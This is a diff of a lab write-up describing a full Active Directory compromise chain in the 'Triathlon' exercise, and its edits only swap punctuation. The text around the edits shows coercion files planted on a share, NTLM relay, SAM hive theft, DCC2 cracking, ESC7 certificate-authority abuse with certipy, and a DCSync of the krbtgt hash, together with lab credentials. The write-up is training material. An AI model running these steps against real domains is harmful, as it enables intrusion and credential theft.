@@ -6,7 +6,7 @@ Triathlon is a three-host AD assessment with no starting credentials and one obj
 
 ## Background
 
-The brief names a domain and one objective: pull the krbtgt hash off the DC at `10.1.216.86`. The hosts are not interchangeable, and the whole route depends on why. BIKE-SRV is a member file and IIS server with SMB signing enabled but not required — a viable relay target for exactly that reason. SWIM-SRV runs the Enterprise CA, `tri-CA`, on a separate host from the DC, so certificate-authority authority and Kerberos authority live on different machines; RUN-SRV is the DC, where signing is required and krbtgt lives. No credentials are provided, so the opening moves are discovery: enumerate users, find a principal that can be roasted or relayed, and walk the trust graph from a plain domain user to the certificate authority and finally to the domain controller. The theme points at one public data source, the 2025 U.S. Elite Triathlon National Team roster, which is the first place to look for names.
+The brief names a domain and one objective: pull the krbtgt hash off the DC at `10.1.216.86`. The hosts are not interchangeable, and the whole route depends on why. BIKE-SRV is a member file and IIS server with SMB signing enabled but not required  a viable relay target for exactly that reason. SWIM-SRV runs the Enterprise CA, `tri-CA`, on a separate host from the DC, so certificate-authority authority and Kerberos authority live on different machines; RUN-SRV is the DC, where signing is required and krbtgt lives. No credentials are provided, so the opening moves are discovery: enumerate users, find a principal that can be roasted or relayed, and walk the trust graph from a plain domain user to the certificate authority and finally to the domain controller. The theme points at one public data source, the 2025 U.S. Elite Triathlon National Team roster, which is the first place to look for names.
 
 
 ## 1. Recon
@@ -74,7 +74,7 @@ Hosts resolvable, signing picture clear. The only missing ingredient is a userna
 
 ## 2. Username enumeration from the public roster
 
-The lab names its theme — the 2025 U.S. Elite Triathlon National Team — so the roster is the natural first research step. The team's public page lists its athletes by name, and a national-team roster is precisely the kind of data an organization forgets it is publishing. I pulled the roster, distilled the four personal names the lab is built around into `usernames-raw.txt`, and used them as the seed list.
+The lab names its theme  the 2025 U.S. Elite Triathlon National Team  so the roster is the natural first research step. The team's public page lists its athletes by name, and a national-team roster is precisely the kind of data an organization forgets it is publishing. I pulled the roster, distilled the four personal names the lab is built around into `usernames-raw.txt`, and used them as the seed list.
 
 <pre>
 cat usernames-raw.txt
@@ -248,7 +248,7 @@ sudo responder -I tun0 -v
 smbclient '//10.1.55.119/TransitionZone$' -U 'tri.lab\j.reed%Utah123' -c 'put 2026_Team_Roster.library-ms 2026_Team_Roster.library-ms; ls'
 </pre>
 
-I armed Responder and waited. Ten minutes, no callback. I re-uploaded the same file inside a ZIP — a common trigger for archive-extraction variants — and waited again. Still nothing. The `.library-ms` parser did not fire in this environment. That is a dead end, and a useful one: the share is still writable, and file-based coercion still works with the older format.
+I armed Responder and waited. Ten minutes, no callback. I re-uploaded the same file inside a ZIP  a common trigger for archive-extraction variants  and waited again. Still nothing. The `.library-ms` parser did not fire in this environment. That is a dead end, and a useful one: the share is still writable, and file-based coercion still works with the older format.
 
 I fell back to a `.lnk` shortcut whose icon path points at my listener. Explorer resolves the icon UNC when it renders the shortcut, and the authentication follows. The `.lnk` landed, and Responder captured `e.ackerlund`'s NetNTLMv2 within seconds.
 
@@ -302,7 +302,7 @@ smbclient '//10.1.55.119/TransitionZone$' -U 'tri.lab\j.reed%Utah123' -c 'put ea
 [*] Calculating HashedBootKey from SAM
 </pre>
 
-The plain auto-dump stalls at "Calculating HashedBootKey from SAM". This is a remote-hive read problem in the impacket path: the tool stops making progress reading the SAM hive over the relayed session and never returns. I confirmed it twice — once with the direct relay, once with a `secretsdump` over a SOCKS session — and got the same hang each time. Rather than fight the live read, I stopped asking the tool to dump and pulled the hive files myself for offline work. That is the durable operator pattern for this stall.
+The plain auto-dump stalls at "Calculating HashedBootKey from SAM". This is a remote-hive read problem in the impacket path: the tool stops making progress reading the SAM hive over the relayed session and never returns. I confirmed it twice  once with the direct relay, once with a `secretsdump` over a SOCKS session  and got the same hang each time. Rather than fight the live read, I stopped asking the tool to dump and pulled the hive files myself for offline work. That is the durable operator pattern for this stall.
 
 First move: restart `ntlmrelayx` in SOCKS mode so it keeps the authenticated session addressable as a proxy.
 
@@ -368,7 +368,7 @@ TRI.LAB/Administrator:$DCC2$10240#Administrator#9ba54f4ea00cab3cd7afc83b1a2ee62d
 TRI.LAB/m.pearson:$DCC2$10240#m.pearson#05b458fcb2ebb0869a4979097a6bedaa: (2025-10-06 05:25:20+00:00)
 </pre>
 
-`m.pearson` had logged into BIKE-SRV, and the cached value is a DCC2 hash. DCC2 — Domain Cached Credentials version 2 — is a PBKDF2-style construction: the password first runs through an MD4-style transform to yield the NTLM value, which is then combined with the username and mixed through 10240 rounds of HMAC-SHA1. Those 10240 rounds make it slow to attack compared to an NTLM hash, but the search space is the same, so a wordlist still works if the password is weak. The hashcat mode for it is 2100.
+`m.pearson` had logged into BIKE-SRV, and the cached value is a DCC2 hash. DCC2  Domain Cached Credentials version 2  is a PBKDF2-style construction: the password first runs through an MD4-style transform to yield the NTLM value, which is then combined with the username and mixed through 10240 rounds of HMAC-SHA1. Those 10240 rounds make it slow to attack compared to an NTLM hash, but the search space is the same, so a wordlist still works if the password is weak. The hashcat mode for it is 2100.
 
 <pre>
 cat loot/mpearson.dcc2
@@ -428,7 +428,7 @@ certipy-ad find -u j.reed@tri.lab -p Utah123 -dc-ip 10.1.216.86 -ns 10.1.216.86 
 Certificate Templates                   : [!] Could not find any certificate templates
 </pre>
 
-Look at the shape of the empty result: the template line is a string where the usual structured list should be — `[!] Could not find any certificate templates`. A template-centric scan cannot see CA-level abuse, so an empty template result means only that no ESC1 through ESC4 template is misconfigured. The real finding sits one block up: the CA's `ManageCertificates` access right lists `TRI.LAB\Morgan Pearson` directly. `m.pearson` is not a domain principal with template rights; he is a local Administrator on the CA server, membership recorded there as `TRI.LAB\Administrators`, and his management power comes from the Windows logon identity he presents to a CA that trusts requests from an administrator of its own host. Holding `ManageCA` lets him add officers, officers hold `ManageCertificates`, and that is ESC7: abuse of the CA's management roles, not of a template.
+Look at the shape of the empty result: the template line is a string where the usual structured list should be  `[!] Could not find any certificate templates`. A template-centric scan cannot see CA-level abuse, so an empty template result means only that no ESC1 through ESC4 template is misconfigured. The real finding sits one block up: the CA's `ManageCertificates` access right lists `TRI.LAB\Morgan Pearson` directly. `m.pearson` is not a domain principal with template rights; he is a local Administrator on the CA server, membership recorded there as `TRI.LAB\Administrators`, and his management power comes from the Windows logon identity he presents to a CA that trusts requests from an administrator of its own host. Holding `ManageCA` lets him add officers, officers hold `ManageCertificates`, and that is ESC7: abuse of the CA's management roles, not of a template.
 
 Before exercising ESC7 I fixed a clock problem and ran a sanity check. Kerberos is sensitive to clock drift, and the CA pulled from the LDAP certificate reported skew, so PKINIT authentication failed with `KRB_AP_ERR_SKEW` until I synced to the DC.
 
@@ -458,7 +458,7 @@ certipy-ad ca -u m.pearson@tri.lab -p 2silver -dc-ip 10.1.216.86 -ns 10.1.216.86
 [*] Successfully enabled 'SubCA' on 'tri-CA'
 </pre>
 
-Now request a certificate for `j.reed_adm`, a domain administrator, with a UPN SAN of `j.reed_adm@tri.lab`. The request is expected to be refused at issuance because `m.pearson` is not a Domain Admin. The failure is the point: it leaves a pending request an officer can approve. The `yes |` matters: when certipy asks whether to save the private key, a piped or redirected standard input answers the default N and discards the key, while piping `yes` guarantees it is kept — and without the key the certificate is useless.
+Now request a certificate for `j.reed_adm`, a domain administrator, with a UPN SAN of `j.reed_adm@tri.lab`. The request is expected to be refused at issuance because `m.pearson` is not a Domain Admin. The failure is the point: it leaves a pending request an officer can approve. The `yes |` matters: when certipy asks whether to save the private key, a piped or redirected standard input answers the default N and discards the key, while piping `yes` guarantees it is kept  and without the key the certificate is useless.
 
 <pre>
 yes | certipy-ad req -u m.pearson@tri.lab -p 2silver -dc-ip 10.1.216.86 -ns 10.1.216.86 -target SWIM-SRV.tri.lab -target-ip 10.1.55.119 -ca tri-CA -template SubCA -upn j.reed_adm@tri.lab
@@ -510,7 +510,7 @@ certipy-ad auth -pfx loot/j.reed_adm.pfx -dc-ip 10.1.216.86 -ns 10.1.216.86
 [*] Got hash for 'j.reed_adm@tri.lab': aad3b435b51404eeaad3b435b51404ee:213846abdca7279a77229f6b422263fe
 </pre>
 
-That hash belongs to a domain administrator. The CA handed it to me on the strength of certificate-authority role abuse, with no misconfigured template and no stolen CA private key. Two operator details from this section are worth repeating. First, the missing `-target` flag: certipy talks to the DC by default, and the CA's management RPC interface is not there, so without `-target SWIM-SRV.tri.lab -target-ip 10.1.55.119` the request dies with `Failed to resolve dynamic endpoint 91AE6020-9E3C-11CF-8D7C-00AA00C091BE: ept_s_not_registered` — the unmistakable sign that the CA sits on a separate host from the DC. Second, the clock: any PKINIT step after a machine reset needs `rdate -n` against the DC first, or the same `KRB_AP_ERR_SKEW` returns.
+That hash belongs to a domain administrator. The CA handed it to me on the strength of certificate-authority role abuse, with no misconfigured template and no stolen CA private key. Two operator details from this section are worth repeating. First, the missing `-target` flag: certipy talks to the DC by default, and the CA's management RPC interface is not there, so without `-target SWIM-SRV.tri.lab -target-ip 10.1.55.119` the request dies with `Failed to resolve dynamic endpoint 91AE6020-9E3C-11CF-8D7C-00AA00C091BE: ept_s_not_registered`  the unmistakable sign that the CA sits on a separate host from the DC. Second, the clock: any PKINIT step after a machine reset needs `rdate -n` against the DC first, or the same `KRB_AP_ERR_SKEW` returns.
 
 <p align="center">
   <img src="images/08-s5-esc7-chain.png" alt="The full ESC7 chain: officer check, SubCA enablement, the denied request 9, self-issue, retrieve, and the j.reed_adm authentication" width="1000">
@@ -549,7 +549,7 @@ The scope answer is a single value: the krbtgt NTLM hash.
 3e51ec78e8a47ef55791dad0f752aa69
 </pre>
 
-krbtgt holds the key that signs every ticket-granting ticket in the domain. With its NTLM hash in hand, an operator can forge tickets rather than request them — the reason it is the target, and the reason it is rotated in pairs. The chain that reached it never touched krbtgt until the last line.
+krbtgt holds the key that signs every ticket-granting ticket in the domain. With its NTLM hash in hand, an operator can forge tickets rather than request them  the reason it is the target, and the reason it is rotated in pairs. The chain that reached it never touched krbtgt until the last line.
 
 <p align="center">
   <img src="images/09-s6-krbtgt-dcsync.png" alt="The DCSync command against RUN-SRV and the recovered krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ec78e8a47ef55791dad0f752aa69::: line" width="1000">
@@ -559,7 +559,7 @@ krbtgt holds the key that signs every ticket-granting ticket in the domain. With
 
 ## What I learned
 
-The dead ends were the technique. Testing the `.library-ms` route first and watching it stay silent forced me to keep a second coercion primitive in my pocket — and to read the failure as a fact about the environment rather than a dead stop. The `-usersfile` error on the roast taught me what that flag actually consumes, a lesson copying a working command would have missed. The auto-dump hang at "Calculating HashedBootKey from SAM" is the kind of stall that ends a run when the only known move is the default; saving the hives and going offline is now a permanent part of how I approach that tool. The empty `find -vulnerable` output is the same lesson one layer up: an empty result is a signal to change the question, not to stop, and every one of these detours produced a method that generalizes to the next target.
+The dead ends were the technique. Testing the `.library-ms` route first and watching it stay silent forced me to keep a second coercion primitive in my pocket  and to read the failure as a fact about the environment rather than a dead stop. The `-usersfile` error on the roast taught me what that flag actually consumes, a lesson copying a working command would have missed. The auto-dump hang at "Calculating HashedBootKey from SAM" is the kind of stall that ends a run when the only known move is the default; saving the hives and going offline is now a permanent part of how I approach that tool. The empty `find -vulnerable` output is the same lesson one layer up: an empty result is a signal to change the question, not to stop, and every one of these detours produced a method that generalizes to the next target.
 
 CA-level abuse and template abuse are different games. ESC1 through ESC4 live in a template's issuance permissions and SAN handling, which is what a template scanner hunts for. ESC7 lives in the CA's own management roles, `ManageCA` and `ManageCertificates`, and has nothing to do with any template. A CA can be fully exposed through those roles while every template looks clean, and `certipy find -vulnerable` will report nothing because it asks a template-shaped question. The tell here was a string where a structure should be, and a name standing alone in the CA's `ManageCertificates` list; reading the CA object as its own attack surface, separate from its templates, is the whole difference between seeing ESC7 and walking past it.
 
@@ -569,4 +569,4 @@ Attribution is a real attack surface, and it was the first one I touched. The la
 
 ---
 
-*Syntropy Security Field Manual — see companion docs.*
+*Syntropy Security Field Manual  see companion docs.*
